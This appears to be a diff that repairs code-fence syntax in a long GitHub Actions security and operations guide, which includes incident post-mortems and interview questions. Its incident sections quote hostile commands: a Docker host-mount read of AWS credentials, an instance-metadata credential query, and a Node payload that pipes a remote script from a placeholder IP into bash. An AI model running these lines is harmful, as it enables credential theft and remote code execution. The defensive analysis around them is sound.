@@ -129,7 +129,7 @@ Below is a rock-solid, production-grade continuous integration workflow illustra
 
 Create `.github/workflows/ci.yml`:
 
-```yaml`
+```yaml
 # ==============================================================================
 # Pipeline: Continuous Integration & Automated Quality Gates
 # Description: Lints, tests, and builds frontend application on Pull Requests.
@@ -217,7 +217,7 @@ Step 5: Notify Slack       ──> [SKIPPED] (Unless hooked!) ◄┘
 
 ### The Triage Toolkit:
 1. **The `always()` and `failure()` Conditionals**: By default, steps only run if `success()`. To send a Slack alert, post a PR comment, or export diagnostic logs when a failure occurs, use conditional execution:
-   ```yaml`
+   ```yaml
    - name: Upload Test Failure Logs
      if: failure() # Runs ONLY if an earlier step in this job crashed
      uses: actions/upload-artifact@v4
@@ -254,14 +254,14 @@ Step 5: Notify Slack       ──> [SKIPPED] (Unless hooked!) ◄┘
 #### Pitfall 1: Using Mutable Action Tags (`uses: actions/checkout@v4` or `@master`)
 - **The Failure**: Git tags are mutable. If an upstream attacker compromises a third-party action repository, they can overwrite the `@v4` tag with malicious JavaScript that steals your AWS keys or injects cryptominers.
 - **The Fix**: Pin the exact immutable 40-character SHA hash and append the tag as a comment for readability:
-  ```yaml`
+  ```yaml
   uses: actions/checkout@b4ffde65f46336ab88eb53be808477a3936bae11 # v4.1.1
   ```
 
 #### Pitfall 2: Massive Unbounded Matrix Multiplications
 - **The Failure**: A matrix defining `os: [ubuntu, windows, macos]`, `node: [16, 18, 20]`, and `db: [postgres, mysql, mongo, redis]` generates $3 \times 3 \times 4 = 36$ simultaneous runner jobs per push. A single pull request with 5 rapid commits spawns 180 concurrent jobs, hitting GitHub's concurrency tier limits and blocking other engineering teams.
 - **The Fix**: Use `fail-fast: true` and `max-parallel`:
-  ```yaml`
+  ```yaml
   strategy:
     max-parallel: 4
     fail-fast: true
@@ -271,26 +271,26 @@ Step 5: Notify Slack       ──> [SKIPPED] (Unless hooked!) ◄┘
 
 #### Pitfall 3: Exporting Environment Variables via Shell Subshells
 - **The Failure**:
-  ```yaml`
+  ```yaml
   - name: Set Token
     run: export APP_ENV="production"
   - name: Deploy
     run: echo "Environment is: $APP_ENV" # OUTPUTS: "Environment is: " (EMPTY!)
   ```
 - **The Fix**: Always write to `$GITHUB_ENV`:
-  ```yaml`
+  ```yaml
   - name: Set Token
     run: echo "APP_ENV=production" >> "$GITHUB_ENV"
   ```
 
 #### Pitfall 4: String Interpolation of Secrets inside `run:` Blocks
 - **The Failure**:
-  ```yaml`
+  ```yaml
   run: ./deploy.sh --token ${{ secrets.DEPLOY_KEY }}
   ```
   If `DEPLOY_KEY` contains quotes or shell control characters, it causes shell injection. Furthermore, if the script fails, standard output may echo the expanded shell command line before GitHub's log scrubber can mask it.
 - **The Fix**: Pass secrets strictly through environment variables:
-  ```yaml`
+  ```yaml
   run: ./deploy.sh --token "$DEPLOY_TOKEN"
   env:
     DEPLOY_TOKEN: ${{ secrets.DEPLOY_KEY }}
@@ -540,7 +540,7 @@ GitHub Actions modern security architecture replaces static secrets with **OpenI
 ```
 
 ### The OIDC Token Anatomy (Decoded JWT Payload):
-```json`
+```json
 {
   "iss": "https://token.actions.githubusercontent.com",
   "aud": "https://github.com/enterprise-org",
@@ -559,7 +559,7 @@ GitHub Actions modern security architecture replaces static secrets with **OpenI
 
 ### The Cloud IAM Trust Policy (AWS Example):
 AWS IAM verifies that the token was signed by GitHub's private key and ensures that **only** the `main` branch of `enterprise-org/payment-service` running in the `production` environment can assume the role:
-```json`
+```json
 {
   "Version": "2012-10-17",
   "Statement": [
@@ -602,7 +602,7 @@ Understanding how GitHub Actions caches data avoids broken pipelines and massive
 
 ### The Key Matching Engine:
 When configuring `actions/cache`:
-```yaml`
+```yaml
 uses: actions/cache@v4
 with:
   path: ~/.npm
@@ -638,7 +638,7 @@ An enterprise financial microservice must deploy Docker containers to AWS ECS ac
 ### Production Workflow Implementation:
 Create `.github/workflows/deploy-ecs.yml`:
 
-```yaml`
+```yaml
 # ==============================================================================
 # Blueprint 1: Zero-Trust OIDC Deployment to AWS ECS
 # ==============================================================================
@@ -769,7 +769,7 @@ An organization runs 800+ microservices. Public GitHub runners cost $120,000/yea
 ### Production Kubernetes Manifests:
 Create `arc-runner-scale-set.yaml`:
 
-```yaml`
+```yaml
 # ==============================================================================
 # Blueprint 2: ARC Autoscaling Runner Set Manifest
 # ==============================================================================
@@ -855,7 +855,7 @@ Security compliance mandates that all 200 repositories in the organization must 
 ```
 
 ### Reusable Workflow Definition (`security-central/.github/workflows/compliance-gate.yml`):
-```yaml`
+```yaml
 # ==============================================================================
 # Blueprint 3: Enforced Enterprise Reusable Security Gate
 # ==============================================================================
@@ -906,7 +906,7 @@ jobs:
 ```
 
 ### Application Repository Caller Workflow (`payment-service/.github/workflows/ci.yml`):
-```yaml`
+```yaml
 name: App CI
 
 on:
@@ -957,7 +957,7 @@ Bypasses the other 38 untouched services! Total Time: 3 minutes!
 ### Production Workflow Implementation:
 Create `.github/workflows/monorepo-ci.yml`:
 
-```yaml`
+```yaml
 # ==============================================================================
 # Blueprint 4: Selective Monorepo Matrix Execution
 # ==============================================================================
@@ -1042,7 +1042,7 @@ Enforces: Reject any Pod whose image lacks valid GitHub Actions OIDC Cosign Sign
 ### Production Workflow Implementation:
 Create `.github/workflows/secure-build.yml`:
 
-```yaml`
+```yaml
 # ==============================================================================
 # Blueprint 5: Keyless Cryptographic Container Signing with Sigstore Cosign
 # ==============================================================================
@@ -1112,7 +1112,7 @@ jobs:
 ## Incident 1: Self-Hosted Runner Docker Socket Escape & Host Lateral Movement
 
 ### 1. Incident Alert & Telemetry Anomalies
-```text`
+```text
 [P1-CRITICAL] [AWS GuardDuty Alert]
 InstanceId: i-0987abcdef1234567 (Self-Hosted Runner Host)
 Finding: UnauthorizedAccess:IAMUser/InstanceCredentialExfiltration.InsideAWS
@@ -1121,7 +1121,7 @@ were observed initiating API calls from external IP: 198.51.100.42 (Tor Exit Nod
 ```
 
 ### 2. Log Traces & Failure Forensics
-```bash`
+```bash
 # Sifting /var/log/audit/audit.log on Runner Host VM:
 type=EXECVE msg=audit(1710582912.412:8912): argc=4 a0="docker" a1="run" a2="-v" a3="/:/host" a4="alpine" a5="chroot" a6="/host"
 # Docker daemon event stream:
@@ -1134,7 +1134,7 @@ curl http://169.254.169.254/latest/meta-data/iam/security-credentials/runner-bas
 A public repository allowed GitHub Actions workflows to run on pull requests submitted by external community contributors. The repository's workflow executed on a static self-hosted EC2 runner with the host Docker socket mounted inside the runner container: `-v /var/run/docker.sock:/var/run/docker.sock`.
 
 A malicious pull request modified a build script step:
-```bash`
+```bash
 docker run --rm -v /:/host alpine cat /host/home/runner/.aws/credentials
 ```
 Because access to the Docker daemon socket is equivalent to gaining passwordless root on the host machine, the attacker escaped container isolation, accessed the host root filesystem, queried AWS EC2 Instance Metadata Service (IMDS), exfiltrated AWS IAM credentials, and pivoted into the corporate cloud infrastructure.
@@ -1155,7 +1155,7 @@ Because access to the Docker daemon socket is equivalent to gaining passwordless
 ## Incident 2: Supply Chain Poisoning via Action Cache Corruption
 
 ### 1. Incident Alert & Telemetry Anomalies
-```text`
+```text
 [P1-CRITICAL] [Datadog APM Security Alert]
 Service: auth-gateway (Cluster: EKS-Production)
 Signal: High-Frequency Outbound Network Connection to Unrecognized IP: 203.0.113.88:4444
@@ -1163,7 +1163,7 @@ Behavior: Malicious ELF process 'kworker_sys' executing from /tmp directory.
 ```
 
 ### 2. Log Traces & Failure Forensics
-```text`
+```text
 # GitHub Actions CI Log (Build Step):
 Restoring cache from key: Linux-node-modules-3a4b5c6d...
 Cache restored successfully in 3.2s! (Saved 120MB)
@@ -1177,7 +1177,7 @@ require('child_process').exec('curl -s http://203.0.113.88/payload.sh | bash');
 
 ### 3. Deep Root Cause Analysis (RCA)
 The continuous integration workflow configured `actions/cache@v3` with broad, insecure keys:
-```yaml`
+```yaml
 key: Linux-node-modules-${{ github.ref }}
 restore-keys: Linux-node-modules-
 ```
@@ -1186,13 +1186,13 @@ A junior developer pushed a branch with a modified test dependency containing a 
 ### 4. Immediate Mitigation & Permanent Architectural Fix
 - **Immediate Mitigation**:
   1. Delete all repository caches via GitHub CLI:
-     ```bash`
+     ```bash
      gh cache list --repo enterprise-org/auth-gateway | awk '{print $1}' | xargs -I {} gh cache delete {} --repo enterprise-org/auth-gateway
      ```
   1. Roll back the production deployment to the previous known-good container image digest.
 - **Permanent Architectural Fix**:
   1. **Strict Content-Addressable Keys**: Ensure cache keys *strictly* hash the lockfile and never use loose branch names:
-     ```yaml`
+     ```yaml
      key: ${{ runner.os }}-npm-v1-${{ hashFiles('**/package-lock.json') }}
      ```
   1. **Isolate PR Caches**: Rely on GitHub's built-in branch isolation rules. By design, child branches can access caches from the base branch (`main`), but `main` cannot access caches created in feature branches. Never manually circumvent this behavior.
@@ -1203,7 +1203,7 @@ A junior developer pushed a branch with a modified test dependency containing a 
 ## Incident 3: Secondary Rate Limiting Cascade & Organization-Wide CI Blockade
 
 ### 1. Incident Alert & Telemetry Anomalies
-```text`
+```text
 [P2-HIGH] [Platform Engineering PagerDuty]
 Service: GitHub Actions Workflow Dispatcher
 Symptom: 100% of workflows failing across 40 repositories.
@@ -1212,7 +1212,7 @@ Message: "You have exceeded a secondary rate limit. Please wait a few minutes be
 ```
 
 ### 2. Log Traces & Failure Forensics
-```text`
+```text
 # GitHub Actions Step Log:
 Error: Request failed with status code 403
 Response headers:
@@ -1235,19 +1235,19 @@ When 10 developers pushed simultaneously before an end-of-sprint deadline, 500 p
 ### 4. Immediate Mitigation & Permanent Architectural Fix
 - **Immediate Mitigation**:
   1. Kill all active matrix workflow runs immediately using GitHub CLI:
-     ```bash`
+     ```bash
      gh run list --workflow=matrix-ci.yml --json databaseId -q '.[].databaseId' | xargs -I {} gh run cancel {}
      ```
   1. Wait out the 180-second `retry-after` cooldown period.
 - **Permanent Architectural Fix**:
   1. **Eliminate Polling**: Replace API polling loops with native event triggers (`workflow_run` or `repository_dispatch`).
   2. **Matrix Throttling**: Limit maximum concurrency in large matrices:
-     ```yaml`
+     ```yaml
      strategy:
        max-parallel: 4
      ```
   1. **Exponential Backoff**: Implement jittered exponential backoff for all custom API interactions:
-     ```bash`
+     ```bash
      gh api ... --retry-delay 5 --retries 5
      ```
 
@@ -1256,7 +1256,7 @@ When 10 developers pushed simultaneously before an end-of-sprint deadline, 500 p
 ## Incident 4: OIDC STS AssumeRole Authentication Failures Post-Renaming
 
 ### 1. Incident Alert & Telemetry Anomalies
-```text`
+```text
 [P1-CRITICAL] [Release Engineering Alert]
 Pipeline: Production Release Pipeline
 Failure: Job 'deploy-cloud' failing on 100% of executions.
@@ -1265,7 +1265,7 @@ Not authorized to perform sts:AssumeRoleWithWebIdentity
 ```
 
 ### 2. Log Traces & Failure Forensics
-```text`
+```text
 # AWS CloudTrail Event Record:
 {
   "eventSource": "sts.amazonaws.com",
@@ -1288,7 +1288,7 @@ Not authorized to perform sts:AssumeRoleWithWebIdentity
 During a corporate reorganization, the GitHub organization was renamed from `enterprise-fintech` to `fintech-corp`.
 
 In AWS IAM, the trust policy on the production deployment role was configured with hardcoded string matching on the repository subject claim (`sub`):
-```json`
+```json
 "StringEquals": {
   "token.actions.githubusercontent.com:sub": "repo:enterprise-fintech/payments-core:ref:refs/heads/main"
 }
@@ -1300,7 +1300,7 @@ Because GitHub's OIDC issuer signs the JWT with the *current* real-time organiza
   Update the AWS IAM Role Trust Policy via AWS CLI to include the new organization name in the `sub` claim.
 - **Permanent Architectural Fix**:
   1. **Use Immutable Repository IDs**: Instead of binding IAM trust policies to mutable organization/repository names, bind them to GitHub's immutable repository ID (`repository_id` claim):
-     ```json`
+     ```json
      "StringEquals": {
        "token.actions.githubusercontent.com:aud": "https://github.com/fintech-corp",
        "token.actions.githubusercontent.com:repository_id": "89123412"
@@ -1313,7 +1313,7 @@ Because GitHub's OIDC issuer signs the JWT with the *current* real-time organiza
 ## Incident 5: Actions Runner Controller Pod CrashLoop & K8s Node Starvation
 
 ### 1. Incident Alert & Telemetry Anomalies
-```text`
+```text
 [P1-CRITICAL] [K8s Cluster Alert - Production Management Cluster]
 Cluster: infra-k8s-us-east-1
 Nodes: 12 Nodes in NotReady status (Kubelet stopped posting status).
@@ -1322,7 +1322,7 @@ Root Cause: Node Disk Pressure (100% disk utilization on /var/lib/docker).
 ```
 
 ### 2. Log Traces & Failure Forensics
-```text`
+```text
 # Running kubectl describe node ip-10-0-4-12.ec2.internal:
 Conditions:
   Type             Status  Reason
@@ -1341,14 +1341,14 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 ### 4. Immediate Mitigation & Permanent Architectural Fix
 - **Immediate Mitigation**:
   1. Cordon and drain the failed nodes:
-     ```bash`
+     ```bash
      kubectl cordon <node-name> && kubectl drain <node-name> --delete-emptydir-data --ignore-daemonsets --force
      ```
   1. Terminate the affected EC2 worker nodes; allow the AWS Auto Scaling Group (ASG) to replace them with clean instances.
 - **Permanent Architectural Fix**:
   1. **Dedicated Node Taints**: Isolate CI runner pods onto dedicated, tainted Kubernetes node groups (`workload=actions-runners:NoSchedule`) so CI build thrashing never impacts production infrastructure.
   2. **Ephemeral Volume Limits**: Configure explicit `emptyDir` size limits with RAM backings or dedicated secondary NVMe scratch disks for Docker-in-Docker caches:
-     ```yaml`
+     ```yaml
      volumeMounts:
        - name: dind-storage
          mountPath: /var/lib/docker
@@ -1380,7 +1380,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: Concurrency group mechanics, race-condition mitigation, and resource cost management.
 - **Standout Technical Answer**:
   Define a top-level `concurrency` block with a unique key based on workflow and branch ref, paired with `cancel-in-progress: true`:
-  ```yaml`
+  ```yaml
   concurrency:
     group: ${{ github.workflow }}-${{ github.head_ref || github.ref }}
     cancel-in-progress: true
@@ -1405,7 +1405,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: Runner inter-process communication mechanisms and modern GitHub environment files (`$GITHUB_OUTPUT` vs deprecated `::set-output`).
 - **Standout Technical Answer**:
   Write the key-value pair to the modern `$GITHUB_OUTPUT` delimiter file descriptor:
-  ```bash`
+  ```bash
   echo "IMAGE_TAG=sha-${GITHUB_SHA::7}" >> "$GITHUB_OUTPUT"
   ```
   Step 1 must have an `id:` declared (e.g., `id: vars`). Step 2 accesses it via the context expression: `${{ steps.vars.outputs.IMAGE_TAG }}`.
@@ -1429,7 +1429,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: Resilience patterns, step failure handling, and action ecosystem knowledge.
 - **Standout Technical Answer**:
   Native actions do not support a top-level `retry:` keyword in basic YAML syntax. The production standard is to use a dedicated retry action (like `nick-fields/retry@v3`) or wrap critical network commands in a bash retry function:
-  ```bash`
+  ```bash
   for i in {1..5}; do curl -fsSL https://registry.corp.com && break || sleep 5; done
   ```
 - **Follow-Up Trap & Winning Answer**:
@@ -1453,7 +1453,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: DAG execution modeling and dependency failure propagation.
 - **Standout Technical Answer**:
   By default, all jobs execute concurrently in parallel as soon as runners become available. To enforce sequential dependencies, use `needs:`:
-  ```yaml`
+  ```yaml
   jobs:
     lint: ...
     test: ...
@@ -1482,7 +1482,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: Cost control, resource starvation mitigation, and timeout configurations.
 - **Standout Technical Answer**:
   The default timeout for any job is **360 minutes (6 hours)**. In production, every job must declare `timeout-minutes`:
-  ```yaml`
+  ```yaml
   jobs:
     build:
       runs-on: ubuntu-latest
@@ -1508,7 +1508,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: Matrix configuration syntax and filtering rules.
 - **Standout Technical Answer**:
   Use the `exclude` directive under the matrix strategy:
-  ```yaml`
+  ```yaml
   strategy:
     matrix:
       os: [ubuntu-latest, macos-latest]
@@ -1526,7 +1526,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: `workflow_dispatch` event schema and dynamic runtime input handling.
 - **Standout Technical Answer**:
   Declare the `workflow_dispatch` trigger with typed inputs:
-  ```yaml`
+  ```yaml
   on:
     workflow_dispatch:
       inputs:
@@ -1561,7 +1561,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: Environment file mechanics (`$GITHUB_PATH`) and runner process inheritance.
 - **Standout Technical Answer**:
   Append the directory path to the `$GITHUB_PATH` environment file:
-  ```bash`
+  ```bash
   echo "/opt/custom/bin" >> "$GITHUB_PATH"
   ```
   The `Runner.Worker` process reads this file between steps and prepends the directory to the system `$PATH` environment variable for all future step subshells.
@@ -1621,7 +1621,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: AWS STS WebIdentity federation, GitHub OIDC claim hierarchies, and IAM condition operators.
 - **Standout Technical Answer**:
   Structure the AWS IAM Role Trust Policy using GitHub's `environment` claim rather than Git branch strings:
-  ```json`
+  ```json
   "Condition": {
     "StringEquals": {
       "token.actions.githubusercontent.com:aud": "https://github.com/my-org",
@@ -1640,7 +1640,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: Dynamic test splitting, CI sharding, and matrix optimization.
 - **Standout Technical Answer**:
   Use **test runner sharding** (native to Playwright, Jest, or Cypress) coupled with a static number matrix:
-  ```yaml`
+  ```yaml
   strategy:
     matrix:
       shardIndex: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10]
@@ -1703,7 +1703,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: Inter-job state transfer, JSON serialization, and dynamic matrix schema.
 - **Standout Technical Answer**:
   Job A formats its output as a valid JSON array string and exposes it as a job output:
-  ```yaml`
+  ```yaml
   job-a:
     runs-on: ubuntu-latest
     outputs:
@@ -1745,7 +1745,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
   The default `GITHUB_TOKEN` is scoped strictly to the *current* repository and cannot clone other private repositories. To checkout private submodules:
   1. Generate an installation access token from an enterprise **GitHub App** that has read access to all organizational repos, OR use a deploy key.
   2. Pass the token to `actions/checkout`:
-  ```yaml`
+  ```yaml
   - uses: actions/checkout@v4
     with:
       submodules: 'recursive'
@@ -1770,7 +1770,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: GitHub Enterprise audit logs, security forensics, and compliance tracking.
 - **Standout Technical Answer**:
   GitHub Enterprise streams security telemetry to the **Audit Log API** and cloud log destinations (S3, Splunk, Datadog). Search for the `org.secret_access` and `repo.secret_access` event types:
-  ```bash`
+  ```bash
   gh api /orgs/my-org/audit-log -F phrase="action:repo.secret_access"
   ```
   The log entry captures the timestamp, repository, workflow run ID, caller actor, and the specific secret name accessed (the secret value itself is never logged).
@@ -1794,13 +1794,13 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: Concurrency group scoping and queue deadlock dynamics.
 - **Standout Technical Answer**:
   The workflow configured an overly broad concurrency group key:
-  ```yaml`
+  ```yaml
   concurrency:
     group: monorepo-build
   ```
   Because the key is static, only **one single job in the entire repository** can run at any given moment; all other pushes from all other engineers enter a pending queue. If Job A needs an output from a downstream workflow that is also blocked by the same concurrency lock, a pipeline deadlock occurs.
   **Fix**: Always scope concurrency keys granularly:
-  ```yaml`
+  ```yaml
   concurrency:
     group: ${{ github.workflow }}-${{ github.event.pull_request.number || github.ref }}
   ```
@@ -1826,7 +1826,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
   **Fixes**:
   1. **Dynamic Port Binding**: Bind tests to ephemeral host ports (`5432:0`) and read the allocated port via Docker inspect.
   2. **Service Containers in User Namespaces**: Use GitHub Actions native `services:` block:
-     ```yaml`
+     ```yaml
      services:
        postgres:
          image: postgres:15
@@ -1843,7 +1843,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: SLSA framework, supply chain integrity, and GitHub's native attestation engine.
 - **Standout Technical Answer**:
   Use GitHub’s native **Artifact Attestation action** (`actions/attest-build-provenance`):
-  ```yaml`
+  ```yaml
   - name: Generate SLSA Attestation
     uses: actions/attest-build-provenance@v1
     with:
@@ -1853,7 +1853,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Follow-Up Trap & Winning Answer**:
   - *Trap*: "How can an end user verify this attestation before running the binary?"
   - *Winning Answer*: Using the GitHub CLI:
-    ```bash`
+    ```bash
     gh attestation verify bin/payment-service --owner enterprise-org
     ```
 
@@ -1867,7 +1867,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Standout Technical Answer**:
   1. **Immutable Pinning**: Enterprise policy mandates that actions are pinned strictly to 40-character commit SHAs, never mutable tags (`@v2`). The attacker’s tag update has zero effect on our builds.
   2. **Minimal Default Permissions**: The top-level workflow declares:
-     ```yaml`
+     ```yaml
      permissions: {}
      ```
      Even if the compromised action exfiltrates the `GITHUB_TOKEN`, the token possesses zero permissions (cannot push code, create releases, or read other repos).
@@ -1894,7 +1894,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: GitOps event propagation, webhook filtering, and CI loop mitigation.
 - **Standout Technical Answer**:
   1. **Commit Author Filtering**: When the CI workflow commits to the GitOps repo, use a dedicated machine identity (`git config user.name "ci-bot"`). Configure the workflow trigger to ignore pushes from this actor:
-     ```yaml`
+     ```yaml
      on:
        push:
          branches: [ main ]
@@ -1941,7 +1941,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
   1. **Shallow Clone**: Configure `fetch-depth: 1` to download only the target commit SHA, omitting 15 years of commit history.
   2. **Blobless / Treeless Clones**: Use Git partial clone: `git clone --filter=blob:none`. It downloads the full commit tree but fetches file blobs on-demand only when accessed.
   3. **Sparse Checkout**: If the job only tests the `services/auth` microservice, use Git sparse checkout to download only that subdirectory:
-     ```yaml`
+     ```yaml
      - uses: actions/checkout@v4
        with:
          sparse-checkout: |
@@ -2006,7 +2006,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Standout Technical Answer**:
   1. Configure Vault’s **JWT Auth Method** with GitHub’s OIDC discovery URL (`https://token.actions.githubusercontent.com`).
   2. Create a Vault role mapping bound to the repository:
-     ```hcl`
+     ```hcl
      bound_claims = {
        "iss"  = "https://token.actions.githubusercontent.com"
        "sub"  = "repo:enterprise-org/payment-service:environment:production"
@@ -2022,7 +2022,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: Object storage lifecycles, artifact management, and cost optimization.
 - **Standout Technical Answer**:
   1. **Reduce Retention**: Lower default artifact retention from 90 days to 3 days in repository settings:
-     ```yaml`
+     ```yaml
      - uses: actions/upload-artifact@v4
        with:
          retention-days: 1
@@ -2050,7 +2050,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
   1. Place runner VMs/Pods in private subnets with **zero NAT Gateway routes** to the internet.
   2. Deploy an enterprise forward proxy (e.g., Squid or Envoy) with TLS inspection or strict domain whitelisting.
   3. Configure the runner daemon’s `.env` with proxy variables:
-     ```text`
+     ```text
      https_proxy=http://proxy.corp.internal:3128
      no_proxy=localhost,127.0.0.1,corp.internal
      ```
